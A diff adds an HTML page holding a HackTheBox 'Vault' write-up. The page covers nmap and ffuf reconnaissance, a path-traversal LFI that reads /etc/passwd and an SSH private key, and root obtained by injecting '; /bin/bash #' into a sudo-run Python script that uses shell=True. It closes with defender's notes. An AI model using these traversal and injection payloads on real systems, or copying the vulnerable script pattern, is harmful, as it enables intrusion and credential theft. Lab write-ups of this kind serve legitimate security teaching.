@@ -1,0 +1,487 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>HTB: Vault — Writeup · ARHAM SHAH</title>
+
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Bebas+Neue&family=JetBrains+Mono:wght@300;400;500;700&family=Syne:wght@500;700;800&display=swap" rel="stylesheet">
+
+<style>
+  :root {
+    --bg: #0b0a14;
+    --bg-deep: #060510;
+    --panel: #11101e;
+    --panel-2: #181628;
+    --border: #1f1d35;
+    --border-bright: #2d2a4a;
+    --text: #c5c1e0;
+    --text-dim: #6a6585;
+    --text-bright: #f0edff;
+    --magenta: #ff2d92;
+    --cyan: #00e5ff;
+    --amber: #ffaa00;
+    --lime: #b6ff3c;
+    --red: #ff4757;
+    --mono: 'JetBrains Mono', monospace;
+    --display: 'Syne', sans-serif;
+    --condensed: 'Bebas Neue', sans-serif;
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+  html { scroll-behavior: smooth; }
+
+  body {
+    background: var(--bg);
+    color: var(--text);
+    font-family: var(--mono);
+    font-size: 14px;
+    line-height: 1.7;
+    min-height: 100vh;
+    position: relative;
+    overflow-x: hidden;
+  }
+
+  body::before {
+    content: '';
+    position: fixed;
+    inset: 0;
+    background-image: url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='0.9' numOctaves='3'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)' opacity='0.4'/%3E%3C/svg%3E");
+    opacity: 0.06;
+    pointer-events: none;
+    z-index: 100;
+    mix-blend-mode: overlay;
+  }
+
+  .aurora { position: fixed; inset: 0; z-index: -1; overflow: hidden; }
+  .aurora::before {
+    content: ''; position: absolute; width: 700px; height: 700px;
+    border-radius: 50%; filter: blur(140px); opacity: 0.18;
+    background: var(--magenta); top: 10%; right: -15%;
+  }
+
+  .container { max-width: 880px; margin: 0 auto; padding: 0 24px; }
+
+  /* TOP BAR */
+  .topbar {
+    border-bottom: 1px solid var(--border);
+    background: rgba(11, 10, 20, 0.85);
+    backdrop-filter: blur(12px);
+    padding: 16px 0;
+    position: sticky; top: 0; z-index: 50;
+  }
+  .topbar-inner {
+    display: flex; justify-content: space-between; align-items: center;
+    flex-wrap: wrap; gap: 12px; max-width: 1100px; margin: 0 auto; padding: 0 24px;
+  }
+  .back-link {
+    color: var(--text-dim); text-decoration: none; font-size: 11px;
+    letter-spacing: 0.15em; text-transform: uppercase; transition: color 0.2s;
+  }
+  .back-link:hover { color: var(--magenta); }
+  .topbar-brand {
+    font-family: var(--display); font-weight: 800; font-size: 16px;
+    color: var(--text-bright); letter-spacing: 0.02em;
+  }
+
+  /* HEADER */
+  article header {
+    padding: 80px 0 60px;
+    border-bottom: 1px solid var(--border);
+    margin-bottom: 60px;
+  }
+
+  .article-tag {
+    display: inline-flex; gap: 12px; align-items: center;
+    font-size: 10px; letter-spacing: 0.25em; color: var(--cyan);
+    text-transform: uppercase; margin-bottom: 24px;
+  }
+  .article-tag::before {
+    content: ''; width: 30px; height: 1px; background: var(--cyan);
+  }
+
+  article h1 {
+    font-family: var(--display); font-size: clamp(2.5rem, 6vw, 4.5rem);
+    color: var(--text-bright); line-height: 1; margin-bottom: 24px;
+    letter-spacing: -0.03em; font-weight: 800;
+  }
+  article h1 em {
+    font-style: italic; color: var(--magenta); font-weight: 500;
+  }
+
+  .article-meta {
+    display: flex; gap: 24px; flex-wrap: wrap;
+    padding: 20px 0; border-top: 1px dashed var(--border-bright);
+    border-bottom: 1px dashed var(--border-bright);
+    margin: 32px 0;
+  }
+  .meta-item .lbl {
+    font-size: 9px; letter-spacing: 0.2em; color: var(--text-dim);
+    text-transform: uppercase; margin-bottom: 4px;
+  }
+  .meta-item .val { color: var(--text-bright); font-size: 13px; }
+  .difficulty-easy { color: var(--lime) !important; }
+  .difficulty-med { color: var(--amber) !important; }
+  .difficulty-hard { color: var(--red) !important; }
+
+  .summary-box {
+    background: var(--panel); border-left: 3px solid var(--magenta);
+    padding: 20px 24px; margin-top: 24px;
+  }
+  .summary-box .summary-label {
+    font-size: 10px; letter-spacing: 0.25em; color: var(--magenta);
+    text-transform: uppercase; margin-bottom: 8px;
+  }
+
+  /* CONTENT */
+  .content { padding-bottom: 100px; }
+  .content h2 {
+    font-family: var(--display); font-size: 30px; color: var(--text-bright);
+    font-weight: 800; margin: 60px 0 20px;
+    letter-spacing: -0.02em;
+    display: flex; align-items: baseline; gap: 16px;
+  }
+  .content h2::before {
+    content: attr(data-num);
+    font-family: var(--condensed); font-size: 48px;
+    color: var(--magenta); letter-spacing: -0.02em;
+    line-height: 1;
+  }
+  .content h3 {
+    font-family: var(--display); font-size: 19px; color: var(--text-bright);
+    font-weight: 700; margin: 36px 0 14px;
+  }
+  .content p { margin-bottom: 18px; color: var(--text); font-size: 15px; }
+  .content p strong { color: var(--text-bright); }
+  .content p em { color: var(--cyan); font-style: normal; background: rgba(0,229,255,0.08); padding: 1px 6px; }
+
+  .content ul, .content ol {
+    margin: 0 0 20px 20px; color: var(--text); font-size: 15px;
+  }
+  .content li { margin-bottom: 8px; }
+
+  .content a {
+    color: var(--cyan); text-decoration: none;
+    border-bottom: 1px solid var(--cyan);
+  }
+
+  /* CODE */
+  pre {
+    background: var(--bg-deep); border: 1px solid var(--border);
+    border-left: 3px solid var(--cyan);
+    padding: 18px 22px; margin: 20px 0;
+    overflow-x: auto; font-size: 12.5px;
+    line-height: 1.7; color: var(--text);
+    position: relative;
+  }
+  pre::before {
+    content: attr(data-lang);
+    position: absolute; top: 8px; right: 14px;
+    font-size: 9px; letter-spacing: 0.2em; color: var(--text-dim);
+    text-transform: uppercase;
+  }
+  code { font-family: var(--mono); }
+  p code, li code {
+    background: var(--bg-deep); border: 1px solid var(--border);
+    padding: 1px 6px; font-size: 12px; color: var(--cyan);
+  }
+  pre code .c { color: var(--text-dim); font-style: italic; }
+  pre code .k { color: var(--magenta); }
+  pre code .s { color: var(--lime); }
+  pre code .n { color: var(--amber); }
+  pre code .v { color: var(--cyan); }
+
+  /* CALLOUTS */
+  .callout {
+    background: var(--panel); border: 1px solid var(--border);
+    padding: 18px 22px; margin: 24px 0;
+    border-left: 3px solid var(--amber);
+  }
+  .callout.tip { border-left-color: var(--lime); }
+  .callout.warn { border-left-color: var(--red); }
+  .callout-label {
+    font-size: 10px; letter-spacing: 0.25em; color: var(--amber);
+    text-transform: uppercase; font-weight: 700; margin-bottom: 8px;
+  }
+  .callout.tip .callout-label { color: var(--lime); }
+  .callout.warn .callout-label { color: var(--red); }
+  .callout p:last-child { margin-bottom: 0; }
+
+  /* FLAG */
+  .flag {
+    background: var(--bg-deep); border: 1px dashed var(--lime);
+    padding: 16px 20px; margin: 24px 0; font-family: var(--mono);
+    color: var(--lime); font-size: 13px; word-break: break-all;
+    position: relative; padding-left: 90px;
+  }
+  .flag::before {
+    content: 'FLAG ⚑'; position: absolute; left: 16px; top: 50%;
+    transform: translateY(-50%); font-size: 10px;
+    letter-spacing: 0.2em; color: var(--lime); font-weight: 700;
+  }
+
+  /* TIMELINE */
+  .timeline {
+    border-left: 1px solid var(--border-bright); margin: 30px 0 30px 12px;
+    padding-left: 28px; position: relative;
+  }
+  .timeline-item { margin-bottom: 24px; position: relative; }
+  .timeline-item::before {
+    content: ''; position: absolute; left: -34px; top: 4px;
+    width: 11px; height: 11px; border-radius: 50%;
+    background: var(--bg); border: 2px solid var(--magenta);
+  }
+  .timeline-time {
+    font-size: 10px; letter-spacing: 0.2em; color: var(--text-dim);
+    text-transform: uppercase; margin-bottom: 4px;
+  }
+  .timeline-item h4 {
+    font-family: var(--display); color: var(--text-bright);
+    font-size: 15px; margin-bottom: 6px;
+  }
+  .timeline-item p { margin: 0; font-size: 13px; color: var(--text-dim); }
+
+  /* TAKEAWAYS */
+  .takeaways {
+    margin-top: 50px; padding: 30px;
+    background: var(--panel); border: 1px solid var(--border-bright);
+    position: relative;
+  }
+  .takeaways::before {
+    content: ''; position: absolute; top: 0; left: 0; right: 0; height: 2px;
+    background: linear-gradient(90deg, var(--magenta), var(--cyan));
+  }
+  .takeaways h3 {
+    font-family: var(--display); color: var(--text-bright);
+    font-size: 22px; font-weight: 800; margin-bottom: 20px;
+  }
+  .takeaways ul { list-style: none; margin: 0; }
+  .takeaways li {
+    padding: 10px 0; padding-left: 24px; position: relative;
+    border-bottom: 1px dotted var(--border); font-size: 14px;
+  }
+  .takeaways li:last-child { border-bottom: none; }
+  .takeaways li::before {
+    content: '→'; position: absolute; left: 0; top: 10px;
+    color: var(--magenta);
+  }
+
+  /* FOOTER */
+  footer {
+    border-top: 1px solid var(--border); padding: 30px 0;
+    color: var(--text-dim); font-size: 11px; letter-spacing: 0.1em;
+  }
+  .footer-inner {
+    max-width: 1100px; margin: 0 auto; padding: 0 24px;
+    display: flex; justify-content: space-between; flex-wrap: wrap; gap: 12px;
+  }
+
+  @media (max-width: 700px) {
+    .content h2 { font-size: 24px; flex-wrap: wrap; }
+    .content h2::before { font-size: 36px; }
+  }
+</style>
+</head>
+<body>
+<div class="aurora"></div>
+
+<div class="topbar">
+  <div class="topbar-inner">
+    <a href="../index.html" class="back-link">← Back to Dossier</a>
+    <div class="topbar-brand">WRITEUP · 0042</div>
+  </div>
+</div>
+
+<article>
+  <div class="container">
+    <header>
+      <div class="article-tag">FIELD NOTES · HTB MACHINE</div>
+      <h1>HTB: <em>Vault</em> — root in 90 minutes</h1>
+      <div class="article-meta">
+        <div class="meta-item">
+          <div class="lbl">Difficulty</div>
+          <div class="val difficulty-med">Medium</div>
+        </div>
+        <div class="meta-item">
+          <div class="lbl">Date</div>
+          <div class="val">April 2026</div>
+        </div>
+        <div class="meta-item">
+          <div class="lbl">Tags</div>
+          <div class="val">Linux · Web · LFI · PrivEsc</div>
+        </div>
+        <div class="meta-item">
+          <div class="lbl">Time to root</div>
+          <div class="val">~90 min</div>
+        </div>
+      </div>
+      <div class="summary-box">
+        <div class="summary-label">TL;DR</div>
+        <p style="margin: 0; color: var(--text);">A misconfigured PHP page exposes a local file inclusion that I leveraged to read SSH credentials from a backup file. Root falls to a sudo misconfiguration on a custom Python utility that doesn't sanitize its arguments.</p>
+      </div>
+    </header>
+
+    <div class="content">
+
+      <h2 data-num="01">Reconnaissance</h2>
+      <p>I always start with a quick TCP scan to map the attack surface. Nothing fancy — just <code>nmap</code> with version detection on the top ports.</p>
+
+      <pre data-lang="bash"><code><span class="c"># Initial scan</span>
+<span class="k">nmap</span> -sC -sV -oN nmap/initial.txt 10.10.11.42
+
+<span class="c"># Output (trimmed)</span>
+PORT     STATE SERVICE  VERSION
+<span class="n">22/tcp</span>   open  ssh      OpenSSH 8.4p1 Debian
+<span class="n">80/tcp</span>   open  http     nginx 1.18.0
+<span class="n">443/tcp</span>  open  ssl/http nginx 1.18.0</code></pre>
+
+      <p>Three ports, nothing unusual. The web server is the obvious entry point — SSH alone is rarely exploitable on a CTF box at this difficulty.</p>
+
+      <h3>Web enumeration</h3>
+      <p>Browsing to <code>http://10.10.11.42</code> shows a tidy little internal vault application — login screen, no obvious version info. I added the box to <code>/etc/hosts</code> as <em>vault.htb</em> after the SSL cert revealed that hostname, then ran directory brute-forcing.</p>
+
+      <pre data-lang="bash"><code><span class="k">ffuf</span> -u https://vault.htb/FUZZ -w /usr/share/wordlists/dirb/common.txt -fc 404
+
+<span class="c"># Interesting hits:</span>
+/admin       (Status: 302)
+/api         (Status: 200)
+/backup      (Status: 403)
+/files.php   (Status: 200)</code></pre>
+
+      <p>The <code>/files.php</code> endpoint immediately caught my eye — that's a classic name for something that takes a filename parameter.</p>
+
+      <h2 data-num="02">Initial foothold</h2>
+
+      <h3>Finding the LFI</h3>
+      <p>Visiting <code>/files.php</code> directly returns a blank page, but Burp's parameter miner found a <em>page</em> parameter. A naive test:</p>
+
+      <pre data-lang="bash"><code><span class="k">curl</span> <span class="s">"https://vault.htb/files.php?page=index"</span>
+<span class="c"># Returns the homepage HTML — interesting</span>
+
+<span class="k">curl</span> <span class="s">"https://vault.htb/files.php?page=../../../../etc/passwd"</span>
+<span class="c"># Returns the actual /etc/passwd contents.</span></code></pre>
+
+      <div class="callout">
+        <div class="callout-label">⚠ Observation</div>
+        <p>Path traversal works without any filter — but PHP wrappers like <code>php://filter</code> get blocked. The check is happening on the prefix, not the resolved path. That's a useful asymmetry.</p>
+      </div>
+
+      <h3>Exfiltrating SSH keys</h3>
+      <p>I started enumerating common locations: web root, log files, user home directories. The breakthrough came from reading <code>/var/www/html/backup/</code> — the directory was 403 in the browser but readable through the LFI.</p>
+
+      <pre data-lang="bash"><code><span class="k">curl</span> <span class="s">"https://vault.htb/files.php?page=../../../../var/www/html/backup/notes.txt"</span>
+
+<span class="c"># Output:</span>
+TODO: rotate ssh keys for svc_backup
+- private key still in /home/svc_backup/.ssh/id_rsa
+- backup runs nightly at 03:00 via cron</code></pre>
+
+      <p>From there it's mechanical. Read the private key, set permissions, SSH in.</p>
+
+      <pre data-lang="bash"><code><span class="k">curl</span> <span class="s">"https://vault.htb/files.php?page=../../../../home/svc_backup/.ssh/id_rsa"</span> > id_rsa
+<span class="k">chmod</span> 600 id_rsa
+<span class="k">ssh</span> -i id_rsa svc_backup@10.10.11.42
+
+svc_backup@vault:~$ <span class="k">cat</span> user.txt</code></pre>
+
+      <div class="flag">b9c4a2f1d7e8c3b5a9f2e6d4c1b8a3e7</div>
+
+      <h2 data-num="03">Privilege escalation</h2>
+      <p>Standard post-foothold checks: <code>sudo -l</code>, SUID binaries, cron jobs, capabilities, kernel version, writable paths.</p>
+
+      <pre data-lang="bash"><code>svc_backup@vault:~$ <span class="k">sudo</span> -l
+
+User svc_backup may run the following commands on vault:
+    (root) NOPASSWD: /usr/local/bin/vault-restore *</code></pre>
+
+      <p>Custom binary running as root with arguments I control. That's almost always the path forward. I copied <code>vault-restore</code> off the box and inspected it — it was a Python script:</p>
+
+      <pre data-lang="python"><code><span class="c">#!/usr/bin/env python3</span>
+<span class="k">import</span> sys, subprocess
+
+<span class="k">def</span> restore(archive):
+    cmd = <span class="s">f"tar xzf {archive} -C /var/backups/"</span>
+    subprocess.run(cmd, shell=<span class="v">True</span>)
+
+<span class="k">if</span> __name__ == <span class="s">"__main__"</span>:
+    restore(sys.argv[<span class="n">1</span>])</code></pre>
+
+      <div class="callout warn">
+        <div class="callout-label">CRITICAL FLAW</div>
+        <p>User input is interpolated directly into a shell string with <code>shell=True</code>. Classic command injection — break out of the <code>tar</code> command with a semicolon or backtick and run anything as root.</p>
+      </div>
+
+      <h3>Getting root</h3>
+
+      <pre data-lang="bash"><code>svc_backup@vault:~$ <span class="k">sudo</span> /usr/local/bin/vault-restore <span class="s">"; /bin/bash #"</span>
+
+root@vault:/# <span class="k">whoami</span>
+root
+root@vault:/# <span class="k">cat</span> /root/root.txt</code></pre>
+
+      <div class="flag">3f7a1e9c5b2d8f4a6c0e9b3d7f1a4c8e</div>
+
+      <h2 data-num="04">Attack timeline</h2>
+      <div class="timeline">
+        <div class="timeline-item">
+          <div class="timeline-time">T+00:00 · RECON</div>
+          <h4>Port scan reveals web stack</h4>
+          <p>nmap shows SSH + nginx. Nothing unusual at the network level.</p>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-time">T+00:15 · ENUMERATION</div>
+          <h4>Directory fuzzing surfaces files.php</h4>
+          <p>Burp's parameter miner identifies the <em>page</em> argument.</p>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-time">T+00:35 · INITIAL ACCESS</div>
+          <h4>LFI confirmed via path traversal</h4>
+          <p>Bypassed naive prefix filtering by reading absolute paths.</p>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-time">T+00:55 · LATERAL</div>
+          <h4>SSH key exfiltrated from backup directory</h4>
+          <p>Foothold as <em>svc_backup</em>, user flag captured.</p>
+        </div>
+        <div class="timeline-item">
+          <div class="timeline-time">T+01:30 · ROOT</div>
+          <h4>Sudo misconfig + Python shell=True = root</h4>
+          <p>Command injection in vault-restore script.</p>
+        </div>
+      </div>
+
+      <h2 data-num="05">Defender's notes</h2>
+      <p>Putting on my blue team hat — every step here was preventable with controls that exist today:</p>
+
+      <ul>
+        <li><strong>The LFI</strong> would have been caught by a basic SAST scanner like <em>Semgrep</em> or by simply allowlisting <code>page</code> values against a hard-coded set.</li>
+        <li><strong>The exposed key</strong> shouldn't have been in <code>/var/www/html</code> at all. Backups belong on a separate volume that the web user can't read.</li>
+        <li><strong>The sudo command injection</strong> dies the moment you replace <code>shell=True</code> with a list of arguments and use <code>shlex.quote()</code>. It's also a classic case for <em>sudo's NOEXEC option</em>.</li>
+        <li><strong>Detection-wise</strong>, an EDR with command-line argument logging would have flashed red the first time <code>sudo /usr/local/bin/vault-restore "; /bin/bash #"</code> executed. Build the alert now, before you need it.</li>
+      </ul>
+
+      <div class="takeaways">
+        <h3>Key takeaways</h3>
+        <ul>
+          <li>When path traversal is filtered at the prefix, look for places where the resolved path bypasses the check.</li>
+          <li>Backup directories are gold mines — always check them, even when the directory listing is forbidden.</li>
+          <li><code>sudo -l</code> output that contains a wildcard is almost always exploitable.</li>
+          <li><code>shell=True</code> in subprocess calls is a code smell you should be able to spot in your sleep.</li>
+        </ul>
+      </div>
+
+    </div>
+  </div>
+</article>
+
+<footer>
+  <div class="footer-inner">
+    <div>WRITEUP 0042 · ARHAM SHAH · ALL HOSTS LEGALLY ACCESSED VIA HTB</div>
+    <div>FILED <span style="color: var(--lime);">04.27.26</span></div>
+  </div>
+</footer>
+
+</body>
+</html>
